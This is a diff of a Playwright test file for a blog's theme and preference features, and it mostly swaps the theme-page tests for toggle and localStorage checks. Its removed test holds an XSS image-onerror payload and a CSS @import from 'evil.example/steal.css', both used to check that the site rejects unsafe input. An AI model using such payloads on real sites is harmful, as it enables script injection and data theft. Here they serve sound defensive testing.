@@ -1,28 +1,5 @@
 import { expect, test } from '@playwright/test';
 
-test('theme names remain text and unsafe CSS is rejected', async ({ page }) => {
-  const errors: string[] = [];
-  page.on('pageerror', error => errors.push(error.message));
-  await page.goto('/themes');
-  const payload = '<img src=x onerror="window.xss=true">';
-  await page.locator('#theme-name').fill(payload);
-  await page.locator('#theme-css').fill(':root { --color-page-bg: rgb(1, 2, 3); }');
-  await page.locator('#add-theme-btn').click();
-  const card = page.locator('.theme-card').filter({ hasText: payload });
-  await expect(card).toHaveCount(1);
-  await expect(card.locator('img')).toHaveCount(0);
-  await card.click();
-  await page.reload();
-  await expect(page.locator('.theme-card.is-active')).toContainText(payload);
-  await expect.poll(() => page.evaluate(() => getComputedStyle(document.documentElement).getPropertyValue('--color-page-bg').trim())).toBe('rgb(1, 2, 3)');
-  await page.locator('#theme-name').fill('unsafe');
-  await page.locator('#theme-css').fill('@import "https://evil.example/steal.css";');
-  page.once('dialog', dialog => dialog.accept());
-  await page.locator('#add-theme-btn').click();
-  await expect(page.locator('.theme-card')).toHaveCount(4);
-  expect(errors).toEqual([]);
-});
-
 test('malformed or blocked storage cannot break the list and language control', async ({ page }) => {
   const errors: string[] = [];
   page.on('pageerror', error => errors.push(error.message));
@@ -38,14 +15,11 @@ test('malformed or blocked storage cannot break the list and language control', 
   expect(errors).toEqual([]);
 });
 
-test('corrupt stored themes are ignored', async ({ page }) => {
+test('corrupt stored preferences are ignored', async ({ page }) => {
   await page.addInitScript(() => {
-    localStorage.setItem('customThemes', 'null');
     localStorage.setItem('activeThemeId', '__proto__');
     localStorage.setItem('tagPreference', 'null');
   });
-  await page.goto('/themes');
-  await expect(page.locator('.theme-card')).toHaveCount(3);
   await page.goto('/');
   await expect(page.locator('#post-list')).toBeVisible();
 });
@@ -62,13 +36,14 @@ for (const width of [1280, 390]) {
     await expect.poll(() => page.locator('article img').evaluateAll(images => images.every(image => (image as HTMLImageElement).complete && (image as HTMLImageElement).naturalWidth > 0))).toBe(true);
     expect(await page.locator('article img').count()).toBeGreaterThan(0);
     await page.screenshot({ path: `test-results/article-${width}.png`, fullPage: true });
-    await page.goto('/themes');
-    await page.locator('.theme-card[data-id="light"]').click();
+    // 太陽月亮按鈕切到淺色；遊戲主題（長按兩秒的彩蛋）重新載入後仍在，樣式檔沒被 CSP 擋下
+    await page.locator('#theme-toggle').click();
     await expect(page.locator('html')).toHaveClass(/light/);
-    await page.locator('.theme-card[data-id="game"]').click();
+    await page.evaluate(() => localStorage.setItem('activeThemeId', 'game'));
     await page.reload();
-    await expect(page.locator('.theme-card.is-active')).toHaveAttribute('data-id', 'game');
-    await page.screenshot({ path: `test-results/themes-${width}.png`, fullPage: true });
+    await expect(page.locator('html')).toHaveAttribute('data-theme', 'game');
+    // 重新載入時由 Layout.astro 以內嵌 <style> 套用（頁面上切換才是 <link>）
+    await expect(page.locator('style[data-theme-id="game"]')).toHaveCount(1);
     expect(errors).toEqual([]);
     await page.evaluate(() => {
       const script = document.createElement('script');
